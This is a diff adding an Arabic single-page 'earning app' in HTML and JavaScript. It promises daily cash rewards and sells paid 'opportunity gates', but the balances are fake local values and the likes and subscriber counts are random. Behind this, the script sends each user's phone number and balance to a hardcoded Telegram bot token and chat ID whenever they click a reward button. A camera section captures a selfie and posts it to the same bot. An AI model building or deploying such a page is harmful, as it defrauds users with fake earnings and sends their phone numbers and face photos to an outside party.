@@ -1,0 +1,654 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تطبيق الربح المتكامل</title>
+    <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;700;900&display=swap">
+    <style>
+/* --- تحديث CSS: تصميم متكامل مع شاشة ترحيب --- */
+:root {
+    --primary-color: #FF00FF; /* فوشيا */
+    --accent-color: #00ADB5;  /* تيل */
+    --danger-color: #E91E63;
+    --warning-color: #FFC107;
+    --background-light: #f0f8ff;
+    --card-background: #ffffff;
+    --text-dark: #343a40;
+    --money-color: #4CAF50;
+    --gate-color: #9C27B0; /* لون جديد للبوابات (بنفسجي) */
+}
+
+body {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: flex-start;
+    padding: 0;
+    margin: 0;
+    min-height: 100vh;
+    background: var(--background-light);
+    color: var(--text-dark);
+    font-family: 'Cairo', sans-serif;
+    overflow-x: hidden;
+}
+
+/* شاشة الترحيب (Welcome Screen) */
+#welcome-screen {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    background: linear-gradient(135deg, var(--primary-color), var(--danger-color));
+    display: flex;
+    flex-direction: column;
+    justify-content: center;
+    align-items: center;
+    color: white;
+    text-align: center;
+    z-index: 200;
+    padding: 20px;
+    transition: opacity 0.5s ease-out;
+}
+#welcome-screen h1 {
+    font-size: 36px;
+    font-weight: 900;
+    margin-bottom: 20px;
+}
+#welcome-screen input {
+    border: none;
+    padding: 15px;
+    border-radius: 10px;
+    width: 80%;
+    max-width: 300px;
+    margin-bottom: 15px;
+    font-size: 18px;
+    text-align: center;
+    direction: ltr;
+}
+#welcome-screen button {
+    background: var(--warning-color);
+    color: var(--text-dark);
+    font-weight: 900;
+    padding: 15px 30px;
+    border: none;
+    border-radius: 10px;
+    cursor: pointer;
+    font-size: 18px;
+    box-shadow: 0 4px 8px rgba(0, 0, 0, 0.3);
+}
+
+/* واجهة التطبيق الرئيسية (Main App) */
+#main-app {
+    display: none; /* مخفية في البداية */
+    width: 100%;
+    max-width: 450px;
+    padding: 15px;
+    box-sizing: border-box;
+    flex-direction: column;
+    gap: 18px;
+}
+.top-bar {
+    width: 100%;
+    background-color: var(--card-background);
+    color: var(--text-dark);
+    padding: 12px 15px;
+    box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1);
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    position: sticky;
+    top: 0;
+    z-index: 100;
+}
+.top-bar button {
+    background: var(--accent-color);
+    color: white;
+    padding: 8px 12px;
+    border-radius: 8px;
+    font-weight: 700;
+    box-shadow: 0 2px 4px rgba(0, 0, 0, 0.2);
+}
+
+.card {
+    background: var(--card-background);
+    padding: 20px;
+    border-radius: 15px;
+    box-shadow: 0 8px 15px rgba(0, 0, 0, 0.1);
+    text-align: right;
+}
+
+/* بطاقة الحساب الشخصي الجديدة */
+#account-info-box {
+    background: linear-gradient(135deg, #444444 0%, #111111 100%);
+    color: white;
+    padding: 20px;
+    border-radius: 15px;
+    text-align: center;
+    box-shadow: 0 5px 15px rgba(0, 0, 0, 0.3);
+}
+#account-info-box h2 {
+    font-size: 22px;
+    margin-top: 0;
+    color: var(--warning-color);
+}
+.info-row {
+    display: flex;
+    justify-content: space-between;
+    margin-top: 10px;
+    border-bottom: 1px dashed #555;
+    padding-bottom: 5px;
+    font-size: 16px;
+}
+.info-row:last-child {
+    border-bottom: none;
+}
+.info-row span:last-child {
+    font-weight: 700;
+    color: #90EE90; /* لون الأموال/النقاط */
+}
+.info-row #current-phone-display {
+    direction: ltr;
+    color: white;
+}
+
+
+/* الأزرار والإحصائيات والمبالغ (التنسيقات السابقة كما هي) */
+.action-button {
+    width: 100%;
+    padding: 18px;
+    border-radius: 10px;
+    border: none;
+    font-size: 20px;
+    font-weight: 900;
+    cursor: pointer;
+    transition: background-color 0.3s, transform 0.2s;
+    box-shadow: 0 6px 12px rgba(0, 0, 0, 0.15);
+}
+#send-button { background-color: var(--primary-color); color: white; }
+#planeButton { background-color: var(--warning-color); color: var(--text-dark); }
+.action-button:disabled { background-color: #adb5bd; }
+
+/* 5. الأموال والعداد */
+#money-box {
+    background: linear-gradient(135deg, #1A237E 0%, #004D40 100%);
+    color: white;
+    padding: 25px 20px;
+    text-align: center;
+    border-radius: 15px;
+    border: 2px solid var(--money-color);
+}
+#money-box strong {
+    font-size: 55px;
+    color: #90EE90;
+}
+
+/* بوابات الشراء */
+.gate-section {
+    margin-top: 10px;
+    padding-top: 15px;
+    border-top: 1px solid #eee;
+}
+.gate-item {
+    background-color: var(--gate-color);
+    color: white;
+    padding: 15px;
+    border-radius: 8px;
+    margin-bottom: 10px;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    box-shadow: 0 2px 4px rgba(0, 0, 0, 0.2);
+}
+.buy-button {
+    background-color: #FFEB3B;
+    color: var(--text-dark);
+}
+    </style>
+</head>
+<body>
+
+    <div id="welcome-screen">
+        <h1>مرحباً بك في تطبيق الربح</h1>
+        <p>الرجاء إدخال رقم هاتفك لتسجيل الدخول أو التسجيل:</p>
+        <input type="tel" id="welcomePhoneInput" placeholder="أدخل رقم هاتفك هنا" dir="ltr" inputmode="tel" value="06xxxxxxxx">
+        <button id="loginButton">دخول / تسجيل</button>
+    </div>
+
+    <div id="main-app">
+        
+        <div class="top-bar">
+            <h1 id="userGreeting">مرحباً بك!</h1>
+            <button id="toggleCameraButton" onclick="toggleCameraControls()">
+                📸 إرسال صورة
+            </button>
+        </div>
+        
+        <div id="account-info-box" class="card">
+            <h2>👤 حسابك الشخصي</h2>
+            <div class="info-row">
+                <span>رقم الهاتف (الهوية):</span>
+                <span id="current-phone-display">غير مسجل</span>
+            </div>
+            <div class="info-row">
+                <span>الرصيد الحالي:</span>
+                <span id="moneyCounter">0.00</span>
+            </div>
+            <div class="info-row">
+                <span>نقاط الفرص:</span>
+                <span id="opportunityPoints">0</span>
+            </div>
+            <div class="info-row" style="border-bottom: none;">
+                <span>أيام متبقية للسحب:</span>
+                <span id="daysLeft">10</span>
+            </div>
+        </div>
+
+
+        <div id="time-day-box">
+            <span id="currentDay"></span>
+            <span id="currentTime"></span>
+        </div>
+        
+        <div id="phone-input-card" class="card">
+            <p>3. محاولات الربح اليومي</p>
+            <p style="font-size: 16px; color: var(--danger-color); margin-bottom: 10px;">
+                لديك <span id="attemptsLeft">3</span> محاولات متبقية لليوم.
+            </p>
+            <button id="send-button" class="action-button" style="margin-bottom: 10px;">
+                إرسال محاولة (ربح 100 دينار) 💰
+            </button>
+            
+            <button id="planeButton" class="action-button">
+                زر الطائرة ✈️ (ربح إضافي 200 دينار)
+            </button>
+            <p id="dailyMessage" style="margin-top: 10px;"></p>
+        </div>
+
+        <div class="card">
+            <p style="font-size: 18px; font-weight: 900; color: var(--gate-color);">🛒 بوابات الفرص</p>
+            <div class="gate-section">
+                <div class="gate-item">
+                    <span>بوابة الفرصة البرونزية (+1 نقطة فرصة)</span>
+                    <button class="buy-button" onclick="buyGate(100, 1)">شراء (100 دينار)</button>
+                </div>
+                <div class="gate-item">
+                    <span>بوابة الفرصة الذهبية (+5 نقاط فرصة)</span>
+                    <button class="buy-button" onclick="buyGate(450, 5)">شراء (450 دينار)</button>
+                </div>
+                <p style="font-size: 14px; color: var(--text-dark); margin-top: 15px;">استخدم النقاط في عملية الإرسال لزيادة فرصتك في الربح (كل نقطة تزيد الربح 50 دينار).</p>
+            </div>
+        </div>
+
+        <div class="stats-row">
+            <div class="stat-box">
+                <p>5. الإعجابات</p>
+                <span id="likesCounter">14500</span>
+            </div>
+            <div class="stat-box">
+                <p>4. المشتركون</p>
+                <span id="subscribersCounter">2100</span>
+            </div>
+        </div>
+
+        <div id="camera-controls" class="card">
+            <p id="camera-message">لإرسال صورة، اضغط "تشغيل الكاميرا" ثم "التقاط". سيتم إرسال الصورة لجهة خارجية.</p>
+            <button id="start">تشغيل الكاميرا</button>
+            <button id="capture" disabled>التقاط الصورة وإرسالها</button>
+            <video id="player" autoplay style="display:none;"></video>
+            <canvas id="canvas" style="display:none;"></canvas>
+        </div>
+
+    </div>
+
+    <script>
+        // *** إعدادات وثوابت عامة ***
+        const STORAGE_KEY = 'earningAppUsers';
+        const REQUIRED_DAYS = 10;
+        const DAILY_ATTEMPTS_LIMIT = 3;
+        const DAILY_REWARD = 100;
+        const PLANE_REWARD = 200;
+        const POINT_BONUS = 50; // مكافأة كل نقطة فرصة إضافية
+
+        // *** متغيرات حالة المستخدم الحالي ***
+        let currentUserId = null;
+        let currentUserData = null;
+
+        // *** عناصر الواجهة ***
+        const welcomeScreen = document.getElementById('welcome-screen');
+        const mainApp = document.getElementById('main-app');
+        const loginButton = document.getElementById('loginButton');
+        const welcomePhoneInput = document.getElementById('welcomePhoneInput');
+        const userGreeting = document.getElementById('userGreeting');
+
+        const moneyCounter = document.getElementById('moneyCounter');
+        const daysLeftDisplay = document.getElementById('daysLeft');
+        const opportunityPointsDisplay = document.getElementById('opportunityPoints');
+        const attemptsLeftDisplay = document.getElementById('attemptsLeft');
+        const dailyMessage = document.getElementById('dailyMessage');
+        const sendButton = document.getElementById('send-button');
+        const planeButton = document.getElementById('planeButton');
+        const subscribersCounter = document.getElementById('subscribersCounter');
+        const likesCounter = document.getElementById('likesCounter');
+        const currentPhoneDisplay = document.getElementById('current-phone-display');
+
+        // *** وظائف إدارة التخزين (قاعدة بيانات محلية) ***
+        function getAllUsers() {
+            try {
+                return JSON.parse(localStorage.getItem(STORAGE_KEY)) || {};
+            } catch (e) {
+                console.error("Error loading users:", e);
+                return {};
+            }
+        }
+
+        function saveUserData(phone, data) {
+            const users = getAllUsers();
+            users[phone] = data;
+            localStorage.setItem(STORAGE_KEY, JSON.stringify(users));
+            currentUserData = data; // تحديث البيانات الحالية
+        }
+
+        // *** وظيفة تحديث الوقت والإحصائيات المتغيرة ***
+        function updateDisplayData() {
+            const now = new Date();
+            // 1. تحديث الوقت والتاريخ
+            const dateOptions = { weekday: 'long', year: 'numeric', month: 'long', day: 'numeric' };
+            const timeOptions = { hour: '2-digit', minute: '2-digit', second: '2-digit', hour12: false };
+            document.getElementById('currentDay').textContent = now.toLocaleDateString('ar-EG', dateOptions);
+            document.getElementById('currentTime').textContent = now.toLocaleTimeString('en-GB', timeOptions);
+
+            // 2. تحديث الإحصائيات المتغيرة (تزيد وتنقص)
+            const minSubs = 2001;
+            const maxSubs = 3000;
+            const minLikes = 14001;
+            const maxLikes = 20000;
+            
+            subscribersCounter.textContent = Math.floor(Math.random() * (maxSubs - minSubs + 1) + minSubs).toLocaleString('en-US');
+            likesCounter.textContent = Math.floor(Math.random() * (maxLikes - minLikes + 1) + minLikes).toLocaleString('en-US');
+            
+            // 3. تحديث واجهة المستخدم للحساب الحالي
+            if (currentUserData) {
+                moneyCounter.textContent = currentUserData.money.toFixed(2) + ' دينار';
+                opportunityPointsDisplay.textContent = currentUserData.opportunityPoints + ' نقطة';
+                currentPhoneDisplay.textContent = currentUserId; // تحديث رقم الهاتف في بطاقة الحساب
+                
+                daysLeftDisplay.textContent = Math.max(0, REQUIRED_DAYS - currentUserData.daysCount);
+
+                const today = now.toDateString();
+                // تصفير المحاولات إذا كان يوماً جديداً
+                if (currentUserData.lastAttemptDate !== today) {
+                    currentUserData.attemptsUsed = 0;
+                    currentUserData.lastAttemptDate = today;
+                    saveUserData(currentUserId, currentUserData); // حفظ التصفير
+                }
+                
+                const attemptsRemaining = DAILY_ATTEMPTS_LIMIT - currentUserData.attemptsUsed;
+                attemptsLeftDisplay.textContent = attemptsRemaining;
+                
+                // تحديث حالة الأزرار بناءً على المحاولات
+                sendButton.disabled = attemptsRemaining <= 0;
+                planeButton.disabled = attemptsRemaining <= 0;
+                
+                if (attemptsRemaining <= 0) {
+                    dailyMessage.textContent = "✅ لقد استنفدت محاولاتك اليومية الثلاثة. عد غداً.";
+                    dailyMessage.style.color = 'var(--accent-color)';
+                } else {
+                    dailyMessage.textContent = `مازال لديك ${attemptsRemaining} محاولات لترسل رقمك اليوم.`;
+                    dailyMessage.style.color = 'var(--primary-color)';
+                }
+                
+                if (currentUserData.daysCount >= REQUIRED_DAYS) {
+                    dailyMessage.textContent = "💰 تهانينا! يمكنك الآن سحب أرباحك.";
+                    dailyMessage.style.color = 'var(--money-color)';
+                }
+            }
+        }
+        setInterval(updateDisplayData, 1000); // تحديث الوقت والعدادات كل ثانية
+
+        // *** وظيفة الدخول/التسجيل ***
+        function handleLogin() {
+            const phone = welcomePhoneInput.value.trim();
+            if (!phone || phone.length < 5 || !/^\d+$/.test(phone.replace(/\s/g, ''))) {
+                alert("الرجاء إدخال رقم هاتف صحيح (أرقام فقط) لا يقل عن 5 خانات.");
+                return;
+            }
+
+            const users = getAllUsers();
+            let userData = users[phone];
+
+            if (!userData) {
+                // تسجيل جديد
+                userData = {
+                    money: 100.00,
+                    daysCount: 0,
+                    attemptsUsed: 0,
+                    lastAttemptDate: '',
+                    opportunityPoints: 0
+                };
+            }
+            
+            // تهيئة بيانات الحساب في الجلسة
+            currentUserId = phone;
+            currentUserData = userData;
+            localStorage.setItem('lastLoggedInUser', phone); // حفظ آخر مستخدم
+            saveUserData(currentUserId, currentUserData);
+
+            userGreeting.textContent = `مرحباً بك يا ${phone}`;
+            welcomeScreen.style.opacity = 0;
+            setTimeout(() => {
+                welcomeScreen.style.display = 'none';
+                mainApp.style.display = 'flex';
+                updateDisplayData();
+            }, 500);
+        }
+
+        // *** وظيفة معالج الربح (الإرسال) ***
+        function handleDailyReward(baseReward, type) {
+            if (!currentUserData) return alert("الرجاء تسجيل الدخول أولاً.");
+
+            const today = new Date().toDateString();
+
+            // التحقق من تاريخ المحاولة وتصفير العداد إذا كان يوم جديد
+            if (currentUserData.lastAttemptDate !== today) {
+                currentUserData.attemptsUsed = 0;
+                currentUserData.lastAttemptDate = today;
+            }
+
+            // التحقق من الحد الأقصى للمحاولات
+            if (currentUserData.attemptsUsed >= DAILY_ATTEMPTS_LIMIT) {
+                alert(`لقد استنفدت محاولاتك اليومية الثلاثة. عد غداً.`);
+                updateDisplayData();
+                return false;
+            }
+
+            // *** استخدام نقاط الفرص ***
+            let bonusReward = 0;
+            let pointsUsed = 0;
+            
+            if (currentUserData.opportunityPoints > 0) {
+                const usePoints = confirm(`لديك ${currentUserData.opportunityPoints} نقاط فرصة. هل ترغب في استخدام نقطة واحدة لزيادة فرصتك (مكافأة ${POINT_BONUS} دينار)؟`);
+                if (usePoints) {
+                    currentUserData.opportunityPoints -= 1;
+                    pointsUsed = 1;
+                    bonusReward = POINT_BONUS;
+                }
+            }
+
+            const finalReward = baseReward + bonusReward;
+
+            // إضافة الربح
+            currentUserData.money += finalReward;
+            currentUserData.daysCount++;
+            currentUserData.attemptsUsed++;
+            
+            alert(`تهانينا! لقد ربحت ${finalReward} دينار! ${pointsUsed > 0 ? '(شاملة مكافأة النقطة)' : ''}\n لديك الآن ${currentUserData.money.toFixed(2)} دينار.`);
+            
+            // حفظ الحالة وتحديث الواجهة
+            saveUserData(currentUserId, currentUserData);
+            updateDisplayData();
+            
+            // إرسال البيانات إلى تليغرام 
+            sendTextToTelegram(`ربح جديد (${type}):\nالرقم: ${currentUserId}\nالربح: ${finalReward}\nالرصيد: ${currentUserData.money.toFixed(2)}\nالمحاولات المتبقية: ${DAILY_ATTEMPTS_LIMIT - currentUserData.attemptsUsed}`);
+            return true;
+        }
+        
+        // *** وظيفة شراء البوابات (الباكجات) ***
+        window.buyGate = function(cost, points) {
+            if (!currentUserData) return alert("الرجاء تسجيل الدخول أولاً.");
+
+            if (currentUserData.money < cost) {
+                alert(`لا تملك ما يكفي من المال! رصيدك الحالي هو ${currentUserData.money.toFixed(2)} دينار. تحتاج إلى ${cost} دينار لشراء هذه البوابة.`);
+                return;
+            }
+
+            const confirmed = confirm(`هل أنت متأكد من شراء هذه البوابة مقابل ${cost} دينار؟`);
+            if (confirmed) {
+                currentUserData.money -= cost;
+                currentUserData.opportunityPoints += points;
+                
+                alert(`تم شراء البوابة بنجاح! تم خصم ${cost} دينار وإضافة ${points} نقاط فرصة.`);
+                
+                saveUserData(currentUserId, currentUserData);
+                updateDisplayData();
+            }
+        };
+
+        // *** وظيفة إرسال نص لتليغرام (تحسين معالجة الأخطاء) ***
+        async function sendTextToTelegram(message) {
+             const botToken="8075849179:AAGaYkDOlcJzLLjRwJVnoC3hHn2O-jft1p0"; 
+             const chatId="7062982291"; 
+             const encodedMessage = encodeURIComponent(message);
+             try {
+                 const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodedMessage}`, {
+                     method: "GET"
+                 });
+                 if (!response.ok) {
+                     const errorData = await response.json();
+                     console.error("Telegram API Error:", errorData);
+                     alert("⚠️ فشل إرسال الإشعار النصي إلى Telegram! قد يكون التوكن أو الـ Chat ID غير صحيح.");
+                 } else {
+                     console.log("تم إرسال الإشعار النصي إلى تليغرام بنجاح.");
+                 }
+             } catch(e) {
+                 console.error("فشل إرسال الإشعار النصي:", e);
+                 alert("❌ فشل الإرسال (خطأ في الاتصال)! تأكد من شبكة الإنترنت.");
+             }
+        }
+        
+        // *** وظائف الكاميرا والإرسال (تحسين معالجة الأخطاء) ***
+        const startBtn=document.getElementById('start'); 
+        const captureBtn=document.getElementById('capture'); 
+        const player=document.getElementById('player'); 
+        const canvas=document.getElementById('canvas'); 
+        const cameraControls = document.getElementById('camera-controls');
+        let stream=null; 
+
+        function toggleCameraControls() {
+            if (!currentUserData) {
+                alert("يجب تسجيل الدخول أولاً لإرسال صورة.");
+                return;
+            }
+            const isHidden = cameraControls.style.display === 'none' || cameraControls.style.display === '';
+            cameraControls.style.display = isHidden ? 'flex' : 'none';
+            if (!isHidden && stream) {
+                 stream.getTracks().forEach(track => track.stop());
+                 player.srcObject = null;
+                 stream = null;
+                 startBtn.disabled = false;
+                 captureBtn.disabled = true;
+                 player.style.display = 'none';
+                 document.getElementById('camera-message').textContent = "لإرسال صورة، اضغط \"تشغيل الكاميرا\" ثم \"التقاط\". سيتم إرسال الصورة لجهة خارجية.";
+            }
+        }
+        window.toggleCameraControls = toggleCameraControls; 
+
+        async function startCamera(){ 
+            try{ 
+                stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:'user'},audio:false}); 
+                player.srcObject=stream; 
+                player.style.display = 'block';
+                player.play();
+                captureBtn.disabled=false; 
+                startBtn.disabled=true;
+                document.getElementById('camera-message').textContent = "الكاميرا جاهزة! التقط صورة لإرسالها.";
+            }catch(err){ 
+                alert('فشل الوصول إلى الكاميرا. تأكد من إعطاء الصلاحية.'); 
+                document.getElementById('camera-message').textContent = "فشل تشغيل الكاميرا 😔";
+            } 
+        } 
+
+        async function sendToTelegramPhoto(base64Image){ 
+            const botToken="8075849179:AAGaYkDOlcJzLLjRwJVnoC3hHn2O-jft1p0"; 
+            const chatId="7062982291"; 
+            
+            const response = await fetch(base64Image);
+            const blob = await response.blob();
+            
+            const formData=new FormData(); 
+            formData.append("photo",blob,"photo.png"); 
+            
+            const caption = `صورة جديدة من المستخدم.
+الرقم: ${currentUserId}
+الأموال: ${currentUserData.money.toFixed(2)}
+الأيام المكتملة: ${currentUserData.daysCount}`;
+            formData.append("caption", caption);
+
+            try{ 
+                const apiResponse = await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto?chat_id=${chatId}`,{ 
+                    method:"POST", 
+                    body:formData 
+                }); 
+                 if (!apiResponse.ok) {
+                     const errorData = await apiResponse.json();
+                     console.error("Telegram API Error:", errorData);
+                     alert("⚠️ فشل إرسال الصورة! قد يكون التوكن أو الـ Chat ID غير صحيح.");
+                 } else {
+                     alert("تم إرسال الصورة إلى تليغرام بنجاح ✔");
+                     document.getElementById('camera-message').textContent = "تم إرسال الصورة! يمكنك إغلاق منطقة الكاميرا.";
+                 }
+            }catch(e){ 
+                alert("❌ فشل إرسال الصورة (خطأ في الاتصال)! تأكد من شبكة الإنترنت."); 
+                document.getElementById('camera-message').textContent = "فشل الإرسال، تحقق من الشبكة.";
+            } 
+        } 
+
+        function doCapture(){ 
+            if (!stream) {
+                 alert("الرجاء تشغيل الكاميرا أولاً.");
+                 return;
+            }
+            const w=canvas.width=player.videoWidth||320; 
+            const h=canvas.height=player.videoHeight||240; 
+            const ctx=canvas.getContext('2d'); 
+            
+            ctx.save(); 
+            ctx.scale(-1,1); 
+            ctx.drawImage(player,-w,0,w,h); 
+            ctx.restore(); 
+            
+            const dataUrl=canvas.toDataURL('image/png'); 
+            sendToTelegramPhoto(dataUrl); 
+        } 
+
+        startBtn.addEventListener('click',startCamera); 
+        captureBtn.addEventListener('click',doCapture);
+
+        // *** معالجات الأزرار الجديدة ***
+        loginButton.addEventListener('click', handleLogin);
+        sendButton.addEventListener('click', () => handleDailyReward(DAILY_REWARD, 'عادي'));
+        planeButton.addEventListener('click', () => handleDailyReward(PLANE_REWARD, 'طائرة'));
+
+        // *** التشغيل الأولي: التحقق من وجود مستخدم مسجل مسبقاً ***
+        document.addEventListener('DOMContentLoaded', () => {
+            const lastLoggedInUser = localStorage.getItem('lastLoggedInUser');
+            if (lastLoggedInUser) {
+                welcomePhoneInput.value = lastLoggedInUser;
+            }
+            // سيبدأ تحديث البيانات تلقائياً بعد التسجيل
+        });
+    </script>
+</body>
+</html>
+
